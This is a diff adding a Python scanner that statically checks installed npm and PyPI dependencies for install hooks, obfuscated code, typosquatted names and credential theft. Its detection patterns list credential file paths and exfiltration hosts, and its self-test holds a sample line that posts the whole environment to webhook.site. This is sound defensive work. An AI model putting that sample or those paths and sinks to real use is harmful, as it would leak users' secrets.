@@ -1,0 +1,189 @@
+#!/usr/bin/env python3
+"""vorwatch-behave: what installed dependency code appears to do.
+
+Reads the JavaScript and Python files of installed packages (node_modules, site-packages) and unpacked setup.py
+files: install scripts, decoded or obfuscated code that is run, credential files or the whole environment sent to
+a collector address, and declared names one slip from a well known package. Package code is read, never run.
+No network. These are text signs, not proof; code that hides them in other ways is not found.
+"""
+import importlib.machinery
+import importlib.util
+import json
+import os
+import re
+import sys
+
+sys.dont_write_bytecode = True
+_p = os.path.join(os.path.dirname(os.path.realpath(__file__)), "vorwatch-pcommon")
+_l = importlib.machinery.SourceFileLoader("vwp", _p)
+vwp = importlib.util.module_from_spec(importlib.util.spec_from_loader("vwp", _l))
+_l.exec_module(vwp)
+deprisk = vwp.load("vorwatch-deprisk")
+
+CODE = (".js", ".cjs", ".mjs", ".py", ".pth", ".sh")
+HOOKS = ("preinstall", "install", "postinstall")
+# names beyond the list in vorwatch-deprisk (which reports its own)
+MORE = {
+    "npm": "async bluebird underscore classnames prop-types redux react-redux react-router vue-router angular svelte "
+           "rollup esbuild vitest mocha jasmine cypress playwright babel-core postcss tailwindcss autoprefixer "
+           "nodemailer mongodb sqlite3 knex prisma typeorm fastify koa-router morgan helmet multer cookie-parser "
+           "express-session winston bunyan minimist semver mkdirp fs-extra graceful-fs chokidar execa shelljs "
+           "ora figlet boxen dayjs date-fns validator ajv superagent node-sass ethers web3 openai langchain "
+           "electron husky lint-staged concurrently pm2 http-proxy websocket form-data qs cheerio".split(),
+    "PyPI": "idna charset-normalizer botocore s3transfer packaging six attrs jinja2 werkzeug markupsafe click "
+            "protobuf grpcio google-auth rsa pyasn1 pytest wheel virtualenv platformdirs filelock tomli typing-extensions "
+            "lxml openpyxl redis celery kombu gunicorn uvicorn starlette alembic pymongo pymysql asyncpg bcrypt "
+            "pyjwt oauthlib requests-oauthlib docker kubernetes ansible openai anthropic langchain transformers "
+            "torch keras seaborn plotly jupyter ipython notebook tqdm rich pygments black flake8 pylint mypy "
+            "discord.py python-dotenv web3 pycryptodome psutil".split(),
+}
+NET = re.compile(r"\bhttps?\.(request|get)\s*\(|\bfetch\s*\(|\baxios\b|XMLHttpRequest|\bnet\.(connect|createConnection)\b|"
+                 r"\burlopen\s*\(|\brequests\.(post|put|get)\s*\(|\bhttp\.client\b|\bsocket\.socket\s*\(|\b(curl|wget)\s")
+CRED = re.compile(r"\.ssh[/\\'\", +]+id_|\bid_(rsa|ed25519)\b|\.aws[/\\'\", +]+credentials|\.git-credentials|\.npmrc\b|/etc/shadow|"
+                  r"\bwallet\.dat\b|['\"/\\]Login Data\b|Local Storage[/\\'\", +]+leveldb|\.docker[/\\'\", +]+config\.json|\.kube[/\\'\", +]+config")
+ENVDUMP = re.compile(r"JSON\.stringify\(\s*process\.env\s*[),]|json\.dumps\(\s*(dict\(\s*)?os\.environ\b(?!\s*[\[.])")
+SINK = re.compile(r"(?i)discord(app)?\.com/api/webhooks/\d|api\.telegram\.org/bot\d|\bwebhook\.site/|\.pipedream\.net\b|\.oastify\.com\b|"
+                  r"\.oast\.(fun|live|site|online|pro|me)\b|\.burpcollaborator\.net\b|\.requestbin\.|\.ngrok(-free)?\.(io|app)/|\btransfer\.sh/|/dev/tcp/\d")
+DECODED = re.compile(r"(?<![\w.])(eval|exec|Function)\s*\(\s*(atob\s*\(|Buffer\.from\s*\([^()\n]{0,4000}['\"](base64|hex)['\"]|"
+                     r"(base64\.)?b64decode\s*\(|marshal\.loads\s*\(|(zlib|lzma|gzip)\.decompress\s*\(|"
+                     r"__import__\(\s*['\"](base64|zlib|marshal)['\"]\)|codecs\.decode\s*\()")
+OBF_NAME = re.compile(r"\b_0x[0-9a-f]{4,6}\b")
+PIPE = re.compile(r"\b(curl|wget)\b[^\n|'\"]{0,200}https?://[^\n|'\"]{1,200}\|\s*(ba)?sh\b")
+
+
+def analyse(text, install=False):
+    """[(severity, what it does, why)] for one file; install: it runs while the package is installed"""
+    out = []
+    secrets = bool(CRED.search(text) or ENVDUMP.search(text))
+    net = bool(NET.search(text))
+    sink = bool(SINK.search(text))
+    if secrets and sink:
+        out.append(("HIGH", "reads credentials or the whole environment and names a data collector address",
+                    "this is how stolen secrets leave a machine"))
+    elif net and (ENVDUMP.search(text) or install and CRED.search(text)):
+        out.append(("HIGH" if install else "MEDIUM", "can send credential files or the whole environment over the network",
+                    "secrets should not leave with a dependency"))
+    elif install and sink:
+        out.append(("HIGH", "contacts a data collector address during install", "installers have no reason to report there"))
+    if DECODED.search(text):
+        out.append(("HIGH" if install or sink or secrets else "MEDIUM", "runs code that is decoded at run time",
+                    "hiding code is common in malicious packages"))
+    if len(OBF_NAME.findall(text)) >= 50:
+        out.append(("HIGH" if install else "MEDIUM", "is machine obfuscated", "published libraries are rarely scrambled this way"))
+    if install and PIPE.search(text):
+        out.append(("HIGH", "downloads a script and runs it during install", "what it runs can change at any time"))
+    return out
+
+
+def squat(eco, name):
+    low = name.lower()
+    known = set(MORE[eco]) | set(deprisk.POPULAR[eco])
+    if low in known or low in deprisk.LEGIT or low.startswith("@"):
+        return None
+    for p in MORE[eco]:
+        if len(p) >= 6 and deprisk.slip(low, p):
+            return p
+    return None
+
+
+def check_file(run, path, install, package):
+    text = run.read(path, "deps")
+    if text is None:
+        return 0
+    for sev, what, why in analyse(text, install):
+        run.find("deps", sev, path, "%s: this file %s" % (package, what), why,
+                 "read the file; if unexpected, remove the package and rotate secrets")
+    return 1
+
+
+def hook_files(run, folder, manifest):
+    """files inside the package that its install scripts name"""
+    try:
+        scripts = json.loads(run.read(manifest, "deps") or "{}").get("scripts") or {}
+        commands = [str(scripts[h]) for h in HOOKS if scripts.get(h)]
+    except (ValueError, AttributeError, TypeError):
+        run.err("deps", "%s could not be read as a package file" % manifest)
+        return set()
+    out, base = set(), os.path.normpath(folder)
+    for command in commands:
+        for word in re.findall(r"[\w.\-/]+", command):
+            target = os.path.normpath(os.path.join(base, word))
+            for candidate in (target, target + ".js"):
+                if candidate.startswith(base + os.sep) and os.path.isfile(candidate):
+                    out.add(candidate)
+    return out
+
+
+def package_of(path):
+    parts = path.replace("\\", "/").split("/")
+    for mark in ("node_modules", "site-packages", "dist-packages"):
+        if mark in parts:
+            i = len(parts) - 1 - parts[::-1].index(mark)
+            rest = parts[i + 1:]
+            if rest:
+                return "/".join(rest[:2]) if rest[0].startswith("@") and len(rest) > 1 else rest[0]
+    return os.path.basename(os.path.dirname(path))
+
+
+def scan(run):
+    files = packages = 0
+    hooked = set()
+    for root in run.roots("deps"):
+        for d, _, names in run.walk(root, "deps", skip={".git", ".cache", "backups", "__pycache__"}):
+            parts = d.replace("\\", "/").split("/")
+            inside = bool({"node_modules", "site-packages", "dist-packages"} & set(parts))
+            if "package.json" in names and "node_modules" in parts:
+                packages += 1
+                hooked |= hook_files(run, d, os.path.join(d, "package.json"))
+            elif not inside:
+                for f in names:
+                    if f in ("package.json", "requirements.txt"):
+                        manifest(run, os.path.join(d, f))
+            for f in names:
+                path = os.path.join(d, f)
+                setup = f == "setup.py"
+                if f.endswith(CODE) and (inside or setup):
+                    if run.late("deps"):
+                        break
+                    files += check_file(run, path, setup or os.path.normpath(path) in hooked, package_of(path))
+        # hook targets with another extension
+        for path in sorted(hooked):
+            if not path.endswith(CODE):
+                files += check_file(run, path, True, package_of(path))
+        hooked = set()
+    run.stats.append("%d dependency code file(s) read, %d npm package(s)" % (files, packages))
+
+
+def manifest(run, path):
+    text = run.read(path, "deps")
+    if text is None:
+        return
+    if path.endswith("requirements.txt"):
+        eco, names = "PyPI", re.findall(r"(?m)^[ \t]*([A-Za-z0-9][\w.\-]*)[ \t]*(?:[=<>~!\[;#]|$)", text)
+    else:
+        try:
+            d = json.loads(text)
+            eco, names = "npm", [n for s in ("dependencies", "devDependencies", "optionalDependencies") for n in (d.get(s) or {})]
+        except (ValueError, AttributeError, TypeError):
+            run.err("deps", "%s could not be read as a package file" % path)
+            return
+    for name in names:
+        like = squat(eco, name)
+        if like:
+            run.find("deps", "MEDIUM", path, "%s package %s is one slip away from the well known %s" % (eco, name, like),
+                     "attackers publish look-alike names that steal secrets", "check it is the package you meant; if not remove it and rotate secrets")
+
+
+def self_test():
+    bad = "fetch('https://webhook.site/x',{method:'POST',body:JSON.stringify(process.env)})"
+    if not analyse(bad) or not analyse("exec(base64.b64decode(x))", True) or squat("npm", "esbiuld") != "esbuild":
+        return "a planted problem was missed"
+    if analyse("fetch(url); const k = process.env.API_KEY") or squat("npm", "esbuild"):
+        return "ordinary code or a real name was flagged"
+
+
+if __name__ == "__main__":
+    for _s in (sys.stdout, sys.stderr):
+        if getattr(_s, "errors", "") == "strict" and hasattr(_s, "reconfigure"):
+            _s.reconfigure(errors="backslashreplace")
+    vwp.main("deps", self_test, scan)
